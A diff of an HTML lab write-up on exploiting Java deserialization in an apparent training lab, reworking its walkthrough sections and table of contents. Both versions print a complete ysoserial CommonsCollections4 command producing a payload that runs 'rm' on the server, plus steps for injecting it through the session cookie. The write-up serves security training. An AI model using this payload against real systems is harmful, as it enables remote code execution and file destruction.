@@ -454,32 +454,44 @@
 <p><img alt="Evidence 1 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261223201917.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
-<li><strong>Java Serialization Fingerprinting</strong>: Logged in as <code>wiener:peter</code> and inspected the <code>session</code> cookie, identifying the Base64-encoded Java serialization magic bytes (<code>rO0</code> / <code>AC ED 00 05</code>) and <code>AccessTokenUser</code> class.</li>
-<li><strong>Gadget Chain Generation</strong>: Used <code>ysoserial</code> with the <code>CommonsCollections4</code> payload to generate a Base64-encoded malicious serialized object executing <code>rm /home/carlos/morale.txt</code>.</li>
-<li><strong>Cookie Injection &amp; Deserialization</strong>: Replaced the <code>session</code> cookie in Burp Repeater with the URL-encoded <code>ysoserial</code> payload and submitted the request.</li>
-<li><strong>Remote Code Execution Verification</strong>: Triggered server-side deserialization and confirmed <code>/home/carlos/morale.txt</code> was deleted.</li>
+<li><strong>Authentication &amp; Cookie Inspection</strong>: Accessed the web server, logged in as <code>wiener:peter</code>, and inspected the <code>session</code> cookie on <code>GET /my-account</code>.</li>
+<li><strong>Java Serialization Fingerprinting</strong>: Base64-decoded the <code>session</code> cookie (<code>rO0...</code>), revealing Java serialization of <code>lab.actions.common.serializable.AccessTokenUser</code>.</li>
+<li><strong>Gadget Chain Generation</strong>: Executed <code>ysoserial</code> (<code>CommonsCollections4</code>) to generate a Base64-encoded malicious serialized object running <code>rm /home/carlos/morale.txt</code>.</li>
+<li><strong>Cookie Replacement &amp; RCE</strong>: Replaced the <code>session</code> cookie with the generated payload and submitted the request, deleting <code>/home/carlos/morale.txt</code>.</li>
 </ol>
 <hr />
 <h2 id="2-vulnerability-background">2. Vulnerability Background</h2>
 <p>Java applications that call <code>ObjectInputStream.readObject()</code> on untrusted, client-supplied byte streams (identifiable by the <code>AC ED 00 05</code> header, or <code>rO0</code> in Base64) are vulnerable to <strong>Remote Code Execution (RCE)</strong> whenever exploitable <strong>gadget chains</strong> exist on the classpath. Libraries such as <strong>Apache Commons Collections</strong> contain reflection-based transformer classes (<code>InvokerTransformer</code>, <code>InstantiateTransformer</code>) that <code>ysoserial</code> chains together to execute arbitrary OS commands during deserialization—before type casting even completes.</p>
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
-<h3 id="31-identifying-java-serialization-in-the-session-cookie">3.1 Identifying Java Serialization in the <code>session</code> Cookie</h3>
-<p>We logged in as <code>wiener:peter</code> and captured <code>GET /my-account</code> in Burp Suite. Inspecting the <code>session</code> cookie showed it began with <code>rO0AB...</code>, the Base64 representation of a Java serialized object (<code>lab.actions.common.serializable.AccessTokenUser</code>).</p>
+<h3 id="31-accessing-the-web-server-amp-logging-in">3.1 Accessing the Web Server &amp; Logging In</h3>
+<p>We began by accessing the target web server in the browser.</p>
 <p><img alt="Evidence 2 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261231001431.png" /></p>
+<p>Next, we logged into the application using the provided credentials <code>wiener:peter</code>.</p>
 <p><img alt="Evidence 3 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261231001501.png" /></p>
-<h3 id="32-generating-a-commonscollections4-gadget-chain-with-ysoserial">3.2 Generating a <code>CommonsCollections4</code> Gadget Chain with <code>ysoserial</code></h3>
-<p>Using <code>ysoserial-all.jar</code> (with Java <code>--add-opens</code> flags for modern JDK compatibility), we generated a <code>CommonsCollections4</code> gadget chain to execute <code>rm /home/carlos/morale.txt</code> and Base64-encoded the output:</p>
-<p><img alt="Evidence 4 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261231010324.png" /></p>
-<pre><code class="language-bash">java --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED \
-     --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.runtime=ALL-UNNAMED \
-     --add-opens=java.base/java.net=ALL-UNNAMED \
-     --add-opens=java.base/java.util=ALL-UNNAMED \
-     -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64 -w 0
+<h3 id="32-inspecting-amp-decoding-the-java-serialized-session-cookie">3.2 Inspecting &amp; Decoding the Java Serialized <code>session</code> Cookie</h3>
+<p>Intercepting <code>GET /my-account</code> in Burp Suite revealed a <code>session</code> cookie beginning with <code>rO0AB...</code>:</p>
+<pre><code class="language-http">GET /my-account HTTP/2
+Host: &lt;TARGET_HOST&gt;
+Cookie: session=&lt;REDACTED_SERIALIZED_COOKIE&gt;
 </code></pre>
-<h3 id="33-delivering-the-payload-amp-achieving-rce">3.3 Delivering the Payload &amp; Achieving RCE</h3>
-<p>We replaced the <code>session</code> cookie in Burp Repeater with the URL-encoded Base64 <code>ysoserial</code> payload and sent the request. Although the server threw a <code>ClassCastException</code> after <code>readObject()</code> completed, the <code>CommonsCollections4</code> gadget chain executed during deserialization and deleted <code>/home/carlos/morale.txt</code>.</p>
+<p>Base64-decoding the <code>session</code> cookie confirmed that the application uses Java serialization (<code>lab.actions.common.serializable.AccessTokenUser</code>):</p>
+<pre><code class="language-text">lab.actions.common.serializable.AccessTokenUser
+...Ljava/lang/String;...
+</code></pre>
+<p><img alt="Evidence 4 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261231010324.png" /></p>
+<h3 id="33-generating-a-commonscollections4-gadget-chain-with-ysoserial">3.3 Generating a <code>CommonsCollections4</code> Gadget Chain with <code>ysoserial</code></h3>
+<p>We used <code>ysoserial-all.jar</code> with the <code>CommonsCollections4</code> payload (passing <code>--add-opens</code> flags for JDK compatibility) to generate a Base64-encoded serialized object executing <code>rm /home/carlos/morale.txt</code>:</p>
+<pre><code class="language-bash">java \
+   --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.trax=ALL-UNNAMED \
+   --add-opens=java.xml/com.sun.org.apache.xalan.internal.xsltc.runtime=ALL-UNNAMED \
+   --add-opens=java.base/java.net=ALL-UNNAMED \
+   --add-opens=java.base/java.util=ALL-UNNAMED \
+   -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64 -w 0
+</code></pre>
 <p><img alt="Evidence 5 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261231005815.png" /></p>
+<h3 id="34-delivering-the-payload-via-the-session-cookie">3.4 Delivering the Payload via the <code>session</code> Cookie</h3>
+<p>Finally, we replaced the <code>session</code> cookie value with the generated payload and submitted the request, triggering server-side deserialization and deleting <code>/home/carlos/morale.txt</code>.</p>
 <p><img alt="Evidence 6 — Lab 35: Exploiting Java Deserialization with Apache Commons" src="../images/Pasted%20image%2020261231005947.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
@@ -532,9 +544,10 @@
     <li style="padding-left: 12px; font-size: 12.5px;"><a href="#attack-chain-summary" class="toc-link">Attack Chain Summary</a></li>
     <li><a href="#2-vulnerability-background" class="toc-link">2. Vulnerability Background</a></li>
     <li><a href="#3-exploitation-walkthrough" class="toc-link">3. Exploitation Walkthrough</a></li>
-    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#31-identifying-java-serialization-in-the-session-cookie" class="toc-link">3.1 Identifying Java Serialization in the session Cookie</a></li>
-    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#32-generating-a-commonscollections4-gadget-chain-with-ysoserial" class="toc-link">3.2 Generating a CommonsCollections4 Gadget Chain with ysoserial</a></li>
-    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#33-delivering-the-payload-amp-achieving-rce" class="toc-link">3.3 Delivering the Payload &amp; Achieving RCE</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#31-accessing-the-web-server-amp-logging-in" class="toc-link">3.1 Accessing the Web Server &amp; Logging In</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#32-inspecting-amp-decoding-the-java-serialized-session-cookie" class="toc-link">3.2 Inspecting &amp; Decoding the Java Serialized session Cookie</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#33-generating-a-commonscollections4-gadget-chain-with-ysoserial" class="toc-link">3.3 Generating a CommonsCollections4 Gadget Chain with ysoserial</a></li>
+    <li style="padding-left: 12px; font-size: 12.5px;"><a href="#34-delivering-the-payload-via-the-session-cookie" class="toc-link">3.4 Delivering the Payload via the session Cookie</a></li>
     <li><a href="#4-business-impact-amp-risk-assessment" class="toc-link">4. Business Impact &amp; Risk Assessment</a></li>
     <li><a href="#5-remediation-amp-security-controls" class="toc-link">5. Remediation &amp; Security Controls</a></li>
     <li><a href="#6-tools-used" class="toc-link">6. Tools Used</a></li>
